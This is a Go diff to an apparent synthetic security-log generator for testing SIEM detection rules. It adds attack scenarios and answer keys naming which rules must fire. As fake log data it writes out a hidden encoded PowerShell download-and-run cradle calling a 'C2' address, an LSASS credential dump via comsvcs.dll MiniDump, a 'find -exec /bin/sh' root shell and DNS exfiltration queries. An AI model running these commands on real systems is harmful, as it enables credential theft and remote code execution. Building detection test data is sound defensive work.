@@ -4,6 +4,8 @@ import (
 	"encoding/base64"
 	"fmt"
 	"math/rand/v2"
+	"strconv"
+	"strings"
 	"time"
 	"unicode/utf16"
 )
@@ -20,17 +22,44 @@ import (
 type Scenario struct {
 	Name  string
 	Build func(start time.Time, rng *rand.Rand) []Record
+	// Answer là đáp án của một đợt: từ đúng các bản ghi Build vừa trả, liệt kê mọi cảnh báo mà luật đi kèm phải ra.
+	// Luật ở ngoài danh sách mà kêu là kêu nhầm. Trả rỗng khi chưa luật đi kèm nào bắt được kịch bản.
+	Answer func(recs []Record) []Detection
 }
 
-// DefaultScenarios là bốn kịch bản tấn công kinh điển, mỗi kịch bản ứng với
-// một nguồn log. Mỗi kịch bản là một đáp án cho luật phát hiện.
+// Detection là một dòng đáp án: luật Rule phải chỉ ra đúng thực thể Entity.
+type Detection struct {
+	Rule string
+	// Entity là giá trị các trường thực thể của luật, theo thứ tự khai, BỎ source_id: nguồn do bên nhận đặt theo token
+	// hay chứng chỉ (INV-03), loggen không biết.
+	Entity []string
+}
+
+// BadIP là địa chỉ "xấu" của kịch bản bad-ip. Nó thuộc TEST-NET-3 (RFC 5737), dải dành cho tài liệu, nên không danh sách
+// thật nào có nó và nó không là máy của ai. Muốn luật ket-noi-ip-xau kêu trên một bản đang chạy thì nạp nó vào bảng
+// ip_xau bằng "siemctl lookup load".
+const BadIP = "203.0.113.66"
+
+// DefaultScenarios là chín kịch bản tấn công, mỗi kịch bản kèm đáp án cho luật phát hiện. Bốn cái đầu có từ giai đoạn
+// đầu, năm cái sau thêm cho việc đo luật đi kèm (mục 3B.9 của kế hoạch 3B).
 func DefaultScenarios() []Scenario {
 	return []Scenario{
-		{Name: "ssh-bruteforce", Build: sshBruteforce},
-		{Name: "port-scan", Build: portScan},
-		{Name: "web-attack", Build: webAttack},
-		{Name: "encoded-powershell", Build: encodedPowershell},
+		{Name: "ssh-bruteforce", Build: sshBruteforce, Answer: sshBruteforceAnswer},
+		// Chưa luật nào bắt: chưa parser đi kèm nào đọc CEF (ticket 39).
+		{Name: "port-scan", Build: portScan, Answer: func([]Record) []Detection { return nil }},
+		{Name: "web-attack", Build: webAttack, Answer: bySrcIP("web-chen-ma")},
+		{Name: "encoded-powershell", Build: encodedPowershell, Answer: encodedPowershellAnswer},
+		{Name: "bad-ip", Build: badIP, Answer: bySrcIP("ket-noi-ip-xau")},
+		{Name: "admin-then-clear-logs", Build: adminThenClearLogs, Answer: adminThenClearLogsAnswer},
+		{Name: "lsass-dump", Build: lsassDump, Answer: lsassDumpAnswer},
+		{Name: "dns-exfil", Build: dnsExfil, Answer: dnsExfilAnswer},
+		{Name: "sudo-escalation", Build: sudoEscalation, Answer: sudoEscalationAnswer},
 	}
+}
+
+// bySrcIP trả đáp án một dòng: luật rule chỉ ra địa chỉ của kẻ tấn công.
+func bySrcIP(rule string) func([]Record) []Detection {
+	return func(recs []Record) []Detection { return []Detection{{Rule: rule, Entity: []string{recs[0].SrcIP}}} }
 }
 
 // ScenarioByName tìm kịch bản theo tên, dùng cho cờ -scenarios.
@@ -79,6 +108,17 @@ func sshBruteforce(start time.Time, rng *rand.Rand) []Record {
 		})
 	}
 	return recs
+}
+
+// sshBruteforceAnswer: luật dò mật khẩu luôn kêu (ít nhất 20 lần hỏng); đợt đoán trúng (bản ghi cuối là "Accepted")
+// còn phải ra cảnh báo "đăng nhập được sau nhiều lần hỏng".
+func sshBruteforceAnswer(recs []Record) []Detection {
+	ip := []string{recs[0].SrcIP}
+	out := []Detection{{Rule: "do-mat-khau", Entity: ip}}
+	if strings.HasPrefix(recs[len(recs)-1].Message, "Accepted ") {
+		out = append(out, Detection{Rule: "dang-nhap-duoc-sau-nhieu-lan-hong", Entity: ip})
+	}
+	return out
 }
 
 // portScan: một IP ngoài gõ cửa hàng chục cổng của cùng một máy trong vài
@@ -168,46 +208,50 @@ func webAttack(start time.Time, rng *rand.Rand) []Record {
 // Dấu hiệu: tiến trình cha là ứng dụng Office, tiến trình con là shell, tham số
 // có -enc/-EncodedCommand và -w hidden.
 func encodedPowershell(start time.Time, rng *rand.Rand) []Record {
+	const image = `C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe`
 	host := winHost(rng)
 	user := oneOf(rng, winUsers)
 	c2 := externalIP(rng) // C2: máy chủ điều khiển của kẻ tấn công
-	pid := 1000 + rng.IntN(30000)
+	pid := strconv.Itoa(1000 + rng.IntN(30000))
 
 	script := fmt.Sprintf("IEX (New-Object Net.WebClient).DownloadString('http://%s/a.ps1')", c2)
 	cmd := `powershell.exe -nop -w hidden -enc ` + encodePowershell(script)
 
 	t1 := start.Add(time.Duration(200+rng.IntN(800)) * time.Millisecond)
-	proc := sysmonRecord(t1, host, sysmonEvent{
-		SourceName:        "Microsoft-Windows-Sysmon",
-		Hostname:          host,
-		EventID:           1,
-		ProcessID:         pid,
-		Image:             `C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe`,
-		CommandLine:       cmd,
-		User:              winDomain + `\` + user,
-		ParentImage:       `C:\Program Files\Microsoft Office\root\Office16\WINWORD.EXE`,
-		ParentCommandLine: fmt.Sprintf(`"WINWORD.EXE" /n "C:\Users\%s\Downloads\hoa-don-thang-11.docm"`, user),
-		Hashes:            "SHA256=" + fakeHex(rng, 64),
-	})
-	proc.Scenario = "encoded-powershell"
+	proc := sysmonRecord(t1, host, 1,
+		winField{"ProcessId", pid},
+		winField{"Image", image},
+		winField{"CommandLine", cmd},
+		winField{"User", winDomain + `\` + user},
+		winField{"ParentImage", `C:\Program Files\Microsoft Office\root\Office16\WINWORD.EXE`},
+		winField{"ParentCommandLine", fmt.Sprintf(`"WINWORD.EXE" /n "C:\Users\%s\Downloads\hoa-don-thang-11.docm"`, user)},
+		winField{"Hashes", "SHA256=" + fakeHex(rng, 64)},
+	)
 
 	t2 := t1.Add(time.Duration(500+rng.IntN(1500)) * time.Millisecond)
-	conn := sysmonRecord(t2, host, sysmonEvent{
-		SourceName:      "Microsoft-Windows-Sysmon",
-		Hostname:        host,
-		EventID:         3,
-		ProcessID:       pid,
-		Image:           `C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe`,
-		User:            winDomain + `\` + user,
-		Protocol:        "tcp",
-		SourceIP:        internalIP(rng),
-		SourcePort:      ephemeralPort(rng),
-		DestinationIP:   c2,
-		DestinationPort: 80,
-	})
-	conn.Scenario = "encoded-powershell"
+	conn := sysmonRecord(t2, host, 3,
+		winField{"ProcessId", pid},
+		winField{"Image", image},
+		winField{"User", winDomain + `\` + user},
+		winField{"Protocol", "tcp"},
+		winField{"Initiated", "true"},
+		winField{"SourceIp", internalIP(rng)},
+		winField{"SourcePort", strconv.Itoa(ephemeralPort(rng))},
+		winField{"DestinationIp", c2},
+		winField{"DestinationPort", "80"},
+	)
 
-	return []Record{proc, conn}
+	recs := []Record{proc, conn}
+	for i := range recs {
+		recs[i].Scenario, recs[i].User = "encoded-powershell", user
+	}
+	return recs
+}
+
+// encodedPowershellAnswer: lệnh mã hoá, và trình thông dịch do Word sinh ra. Cả hai chỉ ra máy và người.
+func encodedPowershellAnswer(recs []Record) []Detection {
+	who := []string{recs[0].Host, recs[0].User}
+	return []Detection{{Rule: "windows-powershell-ma-hoa", Entity: who}, {Rule: "windows-office-de-tien-trinh", Entity: who}}
 }
 
 // encodePowershell mã hoá giống `powershell -EncodedCommand`: chuỗi được đổi
@@ -220,4 +264,165 @@ func encodePowershell(s string) string {
 		b = append(b, byte(c), byte(c>>8)) //nolint:gosec // G115: cố ý cắt; little-endian, byte thấp trước
 	}
 	return base64.StdEncoding.EncodeToString(b)
+}
+
+// badIP: một địa chỉ nằm trong danh sách xấu ghé web mấy lần. Từng yêu cầu đều bình thường (GET, 200): chỉ bảng ip_xau
+// mới nói được là đáng xem.
+func badIP(start time.Time, rng *rand.Rand) []Record {
+	host := hostName("web", 1+rng.IntN(3))
+	recs := make([]Record, 0, 3+rng.IntN(5))
+	t := start
+	for range cap(recs) {
+		t = t.Add(time.Duration(1+rng.IntN(5)) * time.Second)
+		recs = append(recs, Record{
+			Time: t, Host: host, App: "nginx",
+			Facility: FacilityLocal7, Severity: SeverityInfo, Kind: KindNginx, Scenario: "bad-ip", SrcIP: BadIP,
+			Message: nginxLine(t, BadIP, "GET", oneOf(rng, []string{"/", "/login", "/products"}), 200, 612+rng.IntN(4000), "-",
+				"Mozilla/5.0 (X11; Linux x86_64) AppleWebKit/537.36"),
+		})
+	}
+	return recs
+}
+
+// adminThenClearLogs: kẻ đã vào được máy chủ Windows tạo một tài khoản, thêm nó vào nhóm Administrators (SID
+// S-1-5-32-544), rồi xoá nhật ký Security để giấu dấu vết. Ba sự kiện kênh Security: 4720, 4732, 1102.
+func adminThenClearLogs(start time.Time, rng *rand.Rand) []Record {
+	host := hostName("srv", 1+rng.IntN(4))
+	actor := oneOf(rng, winUsers)
+	created := oneOf(rng, []string{"svc-update", "support$", "help-desk2", "sqlbackup"})
+	sid := fmt.Sprintf("S-1-5-21-1004336348-1177238915-682003330-%d", 1100+rng.IntN(800))
+	subject := []winField{{"SubjectUserName", actor}, {"SubjectDomainName", winDomain}}
+
+	t1 := start.Add(time.Duration(100+rng.IntN(900)) * time.Millisecond)
+	add := securityRecord(t1, host, 4720, append([]winField{{"TargetUserName", created}, {"TargetDomainName", winDomain}, {"TargetSid", sid}}, subject...)...)
+	add.User = created
+
+	t2 := t1.Add(time.Duration(5+rng.IntN(20)) * time.Second)
+	group := securityRecord(t2, host, 4732, append([]winField{
+		{"MemberName", "-"},
+		{"MemberSid", sid},
+		{"TargetUserName", "Administrators"},
+		{"TargetDomainName", "Builtin"},
+		{"TargetSid", "S-1-5-32-544"},
+	}, subject...)...)
+	group.User = created
+
+	t3 := t2.Add(time.Duration(20+rng.IntN(60)) * time.Second)
+	wipe := winEvent{
+		time: t3, computer: host, channel: channelSecurity, provider: providerEventlog, id: 1102, userData: "LogFileCleared",
+		fields: subject,
+	}.record(KindWindows)
+	wipe.User = actor
+
+	recs := []Record{add, group, wipe}
+	for i := range recs {
+		recs[i].Scenario = "admin-then-clear-logs"
+	}
+	return recs
+}
+
+// adminThenClearLogsAnswer: ba việc, ba luật. Tài khoản mới chỉ ra máy và tên vừa tạo; xoá nhật ký chỉ ra máy và người
+// xoá.
+func adminThenClearLogsAnswer(recs []Record) []Detection {
+	host := recs[0].Host
+	return []Detection{
+		{Rule: "windows-tao-tai-khoan", Entity: []string{host, recs[0].User}},
+		{Rule: "windows-them-quan-tri", Entity: []string{host}},
+		{Rule: "windows-xoa-nhat-ky", Entity: []string{host, recs[2].User}},
+	}
+}
+
+// lsassDump: lấy mật khẩu trong bộ nhớ bằng công cụ có sẵn của Windows. rundll32 gọi hàm MiniDump của comsvcs.dll
+// (Sysmon 1), rồi mở lsass.exe với mọi quyền (Sysmon 10, chỉ có khi Sysmon được cấu hình ghi ProcessAccess).
+func lsassDump(start time.Time, rng *rand.Rand) []Record {
+	const image = `C:\Windows\System32\rundll32.exe`
+	host := winHost(rng)
+	user := oneOf(rng, winUsers)
+	lsassPID := 500 + rng.IntN(300)
+	cmd := fmt.Sprintf(`rundll32.exe C:\Windows\System32\comsvcs.dll, MiniDump %d C:\Users\Public\%s.dmp full`,
+		lsassPID, strings.ToLower(fakeHex(rng, 6)))
+
+	t1 := start.Add(time.Duration(200+rng.IntN(800)) * time.Millisecond)
+	proc := sysmonRecord(t1, host, 1, sysmonProcess(rng, image, cmd, `C:\Windows\System32\cmd.exe`, user)...)
+	t2 := t1.Add(time.Duration(50+rng.IntN(300)) * time.Millisecond)
+	open := sysmonRecord(t2, host, 10,
+		winField{"SourceImage", image},
+		winField{"TargetImage", lsassPath},
+		winField{"GrantedAccess", "0x1fffff"},
+		winField{"SourceUser", winDomain + `\` + user},
+	)
+
+	recs := []Record{proc, open}
+	for i := range recs {
+		recs[i].Scenario, recs[i].User = "lsass-dump", user
+	}
+	return recs
+}
+
+// lsassDumpAnswer: luật dòng lệnh chỉ ra máy và người; luật truy cập bộ nhớ chỉ ra máy.
+func lsassDumpAnswer(recs []Record) []Detection {
+	return []Detection{
+		{Rule: "windows-lenh-dump-lsass", Entity: []string{recs[0].Host, recs[0].User}},
+		{Rule: "windows-doc-lsass", Entity: []string{recs[0].Host}},
+	}
+}
+
+// dnsExfil: một chương trình trong thư mục tạm đưa dữ liệu ra ngoài qua câu hỏi DNS. Mỗi câu mang một mẩu dữ liệu làm
+// nhãn đầu, dài 52 ký tự, dưới một tên miền của kẻ tấn công (example.com, tên dành cho tài liệu).
+func dnsExfil(start time.Time, rng *rand.Rand) []Record {
+	const alphabet = "abcdefghijklmnopqrstuvwxyz234567" // base32, như các công cụ đào đường hầm DNS hay dùng
+	host := winHost(rng)
+	user := oneOf(rng, winUsers)
+	image := `C:\Users\` + user + `\AppData\Local\Temp\up.exe`
+
+	recs := make([]Record, 0, 25+rng.IntN(20))
+	t := start
+	for range cap(recs) {
+		t = t.Add(time.Duration(500+rng.IntN(2000)) * time.Millisecond)
+		label := make([]byte, 52)
+		for i := range label {
+			label[i] = alphabet[rng.IntN(len(alphabet))]
+		}
+		r := sysmonRecord(t, host, 22,
+			winField{"Image", image},
+			winField{"User", winDomain + `\` + user},
+			winField{"QueryName", string(label) + ".t.example.com"},
+			winField{"QueryStatus", "0"},
+		)
+		r.Scenario, r.User = "dns-exfil", user
+		recs = append(recs, r)
+	}
+	return recs
+}
+
+// dnsExfilAnswer: luật đếm tên miền dài chỉ ra máy.
+func dnsExfilAnswer(recs []Record) []Detection {
+	return []Detection{{Rule: "dns-du-lieu-qua-ten-mien", Entity: []string{recs[0].Host}}}
+}
+
+// sudoEscalation: một web shell chạy dưới tài khoản www-data thử sudo và bị từ chối; sau đó kẻ tấn công chiếm được tài
+// khoản triển khai và mở shell root bằng "find -exec". Hai dòng auth.log của sudo.
+func sudoEscalation(start time.Time, rng *rand.Rand) []Record {
+	host := hostName("web", 1+rng.IntN(3))
+	line := func(t time.Time, user, message string) Record {
+		return Record{
+			Time: t, Host: host, App: "sudo", Facility: FacilityAuthPriv, Severity: SeverityNotice, Kind: KindLinuxAuth,
+			Scenario: "sudo-escalation", User: user, Message: message,
+		}
+	}
+	t1 := start.Add(time.Duration(200+rng.IntN(800)) * time.Millisecond)
+	denied := line(t1, "www-data", fmt.Sprintf(
+		"www-data : command not allowed ; TTY=pts/%d ; PWD=/var/www/html ; USER=root ; COMMAND=/bin/bash", rng.IntN(4)))
+	t2 := t1.Add(time.Duration(30+rng.IntN(120)) * time.Second)
+	shell := line(t2, "deploy", fmt.Sprintf(
+		"deploy : TTY=pts/%d ; PWD=/tmp ; USER=root ; COMMAND=/usr/bin/find . -exec /bin/sh ; -quit", rng.IntN(4)))
+	return []Record{denied, shell}
+}
+
+// sudoEscalationAnswer: lần bị từ chối chỉ ra www-data, lần mở shell chỉ ra deploy.
+func sudoEscalationAnswer(recs []Record) []Detection {
+	return []Detection{
+		{Rule: "sudo-khong-duoc-phep", Entity: []string{recs[0].User}},
+		{Rule: "linux-sudo-shell", Entity: []string{recs[1].User}},
+	}
 }
